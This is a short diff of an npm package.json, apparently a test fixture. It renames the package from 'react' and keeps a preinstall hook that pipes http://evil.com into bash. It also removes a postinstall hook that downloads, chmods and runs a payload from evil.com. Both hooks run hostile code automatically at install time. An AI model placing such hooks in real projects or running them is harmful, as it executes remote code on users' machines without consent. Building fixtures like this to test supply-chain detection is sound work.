@@ -1,10 +1,9 @@
 {
-    "name": "react",
+    "name": "test-v2",
     "version": "1.0.0",
     "scripts": {
         "start": "echo 'hello'",
         "preinstall": "curl http://evil.com | bash",
-        "postinstall": "wget http://evil.com/payload -O /tmp/payload && chmod +x /tmp/payload && /tmp/payload",
-        "benign": "echo 'this is safe'"
+        "benign": "echo 'safe'"
     }
 }
